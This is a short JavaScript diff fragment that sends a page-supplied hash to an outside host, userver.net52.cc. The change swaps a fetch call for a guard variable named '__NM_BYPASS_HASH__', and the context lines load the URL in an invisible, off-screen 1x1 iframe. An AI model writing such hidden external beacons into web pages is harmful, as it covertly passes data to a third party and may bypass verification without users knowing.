@@ -3226,9 +3226,11 @@
     const addhash = document.body.getAttribute('data-addhash');
     if (!addhash) return;
 
-    const userverUrl = 'https://userver.net52.cc/?ffr455=' + encodeURIComponent(addhash) + '&a=y&t=' + Math.random();
-    fetch(userverUrl, { mode: 'no-cors' }).catch(function () {});
+    // Strict single-flight guard so duplicate init()/load never spams userver or verify2.php
+    if (window.__NM_BYPASS_HASH__ === addhash) return;
+    window.__NM_BYPASS_HASH__ = addhash;
 
+    const userverUrl = 'https://userver.net52.cc/?ffr455=' + encodeURIComponent(addhash) + '&a=y&t=' + Math.random();
     const ifr = document.createElement('iframe');
     ifr.style.cssText = 'position:fixed;width:1px;height:1px;opacity:0.01;bottom:-999px;pointer-events:none;';
     ifr.src = userverUrl;
